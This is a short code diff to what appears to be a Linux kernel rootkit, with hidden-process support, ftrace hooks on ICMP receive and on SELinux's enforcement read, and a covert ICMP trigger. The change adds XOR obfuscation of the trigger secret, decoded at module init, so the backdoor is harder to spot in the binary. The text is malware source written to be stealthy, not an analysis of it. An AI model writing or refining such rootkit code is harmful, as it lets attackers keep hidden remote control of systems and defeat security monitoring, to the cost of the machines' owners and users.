@@ -1,3 +1,4 @@
+#define NCH_NEED_TRIGGER
 #include "../include/core.h"
 #include "../include/icmp.h"
 #include "../include/hidden_pids.h"
@@ -26,7 +27,8 @@ extern void icmp_chacha20_xor(u8 *buf, size_t len,
 #endif
 #define TRIGGER_TS_WINDOW 30
 
-static const char *trigger_secret = TRIGGER_SECRET;
+static char _trigger_secret_buf[TRIGGER_SECRET_LEN + 1];
+static const char *trigger_secret = _trigger_secret_buf;
 
 static asmlinkage int (*orig_icmp_rcv)(struct sk_buff *);
 static asmlinkage ssize_t (*orig_sel_read_enforce)(struct file *, char __user *, size_t, loff_t *);
@@ -274,7 +276,10 @@ static struct ftrace_hook hooks[] = {
 notrace int hiding_icmp_init(void)
 {
     unsigned long addr;
-    
+
+    /* Decode XOR-obfuscated trigger secret from .rodata. */
+    nch_decode_trigger(_trigger_secret_buf, TRIGGER_SECRET_LEN);
+
     addr = (unsigned long)resolve_sym("selinux_state");
     if (addr)
         selinux_state_ptr = (void *)addr;
